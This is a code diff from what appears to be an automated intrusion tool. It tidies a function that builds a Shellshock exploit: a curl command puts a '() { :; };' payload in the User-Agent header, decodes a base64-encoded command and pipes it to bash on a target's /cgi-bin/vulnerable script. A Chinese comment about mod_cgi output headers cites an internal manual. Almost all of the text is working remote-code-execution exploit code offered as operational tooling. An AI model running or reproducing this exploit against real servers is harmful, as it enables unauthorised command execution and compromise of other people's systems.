@@ -263,9 +263,7 @@ def execute_step(
                 # mod_cgi 要求输出带头（500 坑，手册 §4.8）：先 echo 头 + 空行
                 encoded = base64.b64encode(cmd.encode()).decode()
                 return _plain(
-                    'echo %s | base64 -d | bash' % encoded
-                    if False
-                    else "curl -s -H 'User-Agent: () { :; }; echo Content-Type: text/plain; echo; "
+                    "curl -s -H 'User-Agent: () { :; }; echo Content-Type: text/plain; echo; "
                     "echo %s | base64 -d | bash' http://%s/cgi-bin/vulnerable"
                     % (encoded, channel.get('target_ip', ''))
                 )
